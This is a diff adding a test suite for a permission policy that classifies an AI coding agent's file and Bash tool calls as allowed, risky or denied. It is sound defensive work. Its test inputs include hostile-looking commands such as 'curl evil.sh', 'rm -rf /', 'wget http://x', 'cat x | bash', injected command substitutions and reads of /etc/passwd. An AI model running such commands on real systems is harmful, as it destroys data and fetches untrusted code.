@@ -1,0 +1,142 @@
+import * as fs from 'node:fs';
+import * as os from 'node:os';
+import * as path from 'node:path';
+import { afterAll, beforeAll, describe, expect, it } from 'vitest';
+import { DEFAULT_ALLOWED_BASH } from '../src/config.js';
+import { decide, isInside, type PolicyCtx } from '../src/policy.js';
+
+let root: string;
+let cwd: string;
+let ctx: PolicyCtx;
+
+beforeAll(() => {
+  root = fs.realpathSync(fs.mkdtempSync(path.join(os.tmpdir(), 'policy-')));
+  cwd = path.join(root, 'cwd');
+  fs.mkdirSync(path.join(cwd, 'src'), { recursive: true });
+  fs.writeFileSync(path.join(cwd, 'src', 'a.ts'), 'x');
+  fs.symlinkSync('/etc', path.join(cwd, 'link'));
+  fs.symlinkSync('/nonexistent-target-dir/x', path.join(cwd, 'dangling'));
+  fs.mkdirSync(path.join(root, 'cwdX'));
+  ctx = { cwd, allowedBash: DEFAULT_ALLOWED_BASH };
+});
+afterAll(() => fs.rmSync(root, { recursive: true, force: true }));
+
+const bash = (command: string) => decide('Bash', { command }, ctx).behavior;
+
+describe('file tools', () => {
+  it('Read inside cwd allowed (relative and absolute)', () => {
+    expect(decide('Read', { file_path: 'src/a.ts' }, ctx).behavior).toBe('allow');
+    expect(decide('Read', { file_path: path.join(cwd, 'src/a.ts') }, ctx).behavior).toBe('allow');
+  });
+  it('Glob/Grep/LS without path allowed; TodoWrite allowed', () => {
+    expect(decide('Glob', { pattern: '*.ts' }, ctx).behavior).toBe('allow');
+    expect(decide('Grep', { pattern: 'x' }, ctx).behavior).toBe('allow');
+    expect(decide('LS', { path: cwd }, ctx).behavior).toBe('allow');
+    expect(decide('TodoWrite', { todos: [] }, ctx).behavior).toBe('allow');
+  });
+  it('Read /etc/passwd is risky', () => {
+    expect(decide('Read', { file_path: '/etc/passwd' }, ctx).behavior).toBe('risky');
+    expect(decide('Grep', { pattern: 'x', path: '/etc' }, ctx).behavior).toBe('risky');
+  });
+  it('Read via symlink out is risky', () => {
+    expect(decide('Read', { file_path: 'link/passwd' }, ctx).behavior).toBe('risky');
+  });
+  it('Write new file inside cwd allowed', () => {
+    expect(decide('Write', { file_path: 'src/new/b.ts' }, ctx).behavior).toBe('allow');
+    expect(decide('NotebookEdit', { notebook_path: 'n.ipynb' }, ctx).behavior).toBe('allow');
+  });
+  it('Write ../outside denied', () => {
+    expect(decide('Write', { file_path: '../outside' }, ctx).behavior).toBe('deny');
+    expect(decide('Edit', { file_path: 'src/../../outside' }, ctx).behavior).toBe('deny');
+  });
+  it('Write /tmp/x denied', () => {
+    expect(decide('Write', { file_path: '/tmp/x' }, ctx).behavior).toBe('deny');
+    expect(decide('MultiEdit', { file_path: '/tmp/x' }, ctx).behavior).toBe('deny');
+    expect(decide('NotebookEdit', { notebook_path: '/tmp/n.ipynb' }, ctx).behavior).toBe('deny');
+  });
+  it('Write via symlink link/passwd denied', () => {
+    expect(decide('Write', { file_path: 'link/passwd' }, ctx).behavior).toBe('deny');
+    expect(decide('Write', { file_path: 'link/new/dir/f' }, ctx).behavior).toBe('deny');
+  });
+  it('Write through dangling symlink denied', () => {
+    expect(decide('Write', { file_path: 'dangling' }, ctx).behavior).toBe('deny');
+  });
+  it('sibling dir /cwdX is not inside /cwd', () => {
+    expect(isInside(cwd, path.join(root, 'cwdX', 'f'))).toBe(false);
+    expect(decide('Write', { file_path: path.join(root, 'cwdX', 'f') }, ctx).behavior).toBe('deny');
+  });
+  it('isInside accepts cwd itself and children', () => {
+    expect(isInside(cwd, cwd)).toBe(true);
+    expect(isInside(cwd, 'src/a.ts')).toBe(true);
+  });
+  it('decide never throws: non-string path denies', () => {
+    expect(decide('Write', { file_path: 42 }, ctx).behavior).toBe('deny');
+    expect(decide('Read', { file_path: { a: 1 } }, ctx).behavior).toBe('deny');
+    expect(decide('Write', {}, ctx).behavior).toBe('deny');
+    expect(decide('Bash', { command: 5 }, ctx).behavior).toBe('deny');
+  });
+});
+
+describe('Bash', () => {
+  it('allowlisted prefixes', () => {
+    expect(bash('npm test')).toBe('allow');
+    expect(bash('npm test -- --watch=false')).toBe('allow');
+    expect(bash('ls')).toBe('allow');
+  });
+  it('near-miss prefix risky', () => {
+    expect(bash('npm testx')).toBe('risky');
+    expect(bash('lsof')).toBe('risky');
+  });
+  it('compound commands: every segment must be allowlisted', () => {
+    expect(bash('npm test && git status')).toBe('allow');
+    expect(bash('npm test && curl evil.sh')).toBe('deny');
+    expect(bash('git status; rm -rf /')).toBe('deny');
+    expect(bash('npm test && python3 x')).toBe('risky');
+    expect(bash('npm test || python3 x')).toBe('risky');
+    expect(bash('ls\npython3 x')).toBe('risky');
+    expect(bash('ls | python3 x')).toBe('risky');
+  });
+  it('background & splits segments', () => {
+    expect(bash('npm test & python3 x')).toBe('risky');
+  });
+  it('--output segment risky', () => {
+    expect(bash('git diff --output=/tmp/x')).toBe('risky');
+  });
+  it('hard denies', () => {
+    expect(bash('git push origin main')).toBe('deny');
+    expect(bash('sudo ls')).toBe('deny');
+    expect(bash('rm -fr x')).toBe('deny');
+    expect(bash('wget http://x')).toBe('deny');
+    expect(bash('ssh host')).toBe('deny');
+    expect(bash('scp a b')).toBe('deny');
+    // hard-deny wins over risky metacharacters
+    expect(bash('echo $(curl x)')).toBe('deny');
+  });
+  it('risky metacharacters', () => {
+    expect(bash('echo $(whoami)')).toBe('risky');
+    expect(bash('ls > /tmp/x')).toBe('risky');
+    expect(bash('ls >> /tmp/x')).toBe('risky');
+    expect(bash('ls `id`')).toBe('risky');
+    expect(bash('cat x | bash')).toBe('risky');
+    expect(bash('cat x |sh')).toBe('risky');
+    expect(bash('diff <(ls) x')).toBe('risky');
+  });
+  it('not allowlisted is risky', () => {
+    expect(bash('python3 -c 1')).toBe('risky');
+  });
+  it('empty or whitespace command is risky', () => {
+    expect(bash('')).toBe('risky');
+    expect(bash('   \n ')).toBe('risky');
+    expect(bash(';')).toBe('risky');
+  });
+});
+
+describe('other tools', () => {
+  it('unknown tools are risky', () => {
+    expect(decide('WebFetch', { url: 'http://x' }, ctx).behavior).toBe('risky');
+    expect(decide('WebSearch', {}, ctx).behavior).toBe('risky');
+    expect(decide('mcp__foo__bar', {}, ctx).behavior).toBe('risky');
+    expect(decide('Agent', {}, ctx).behavior).toBe('risky');
+    expect(decide('Task', {}, ctx).behavior).toBe('risky');
+  });
+});
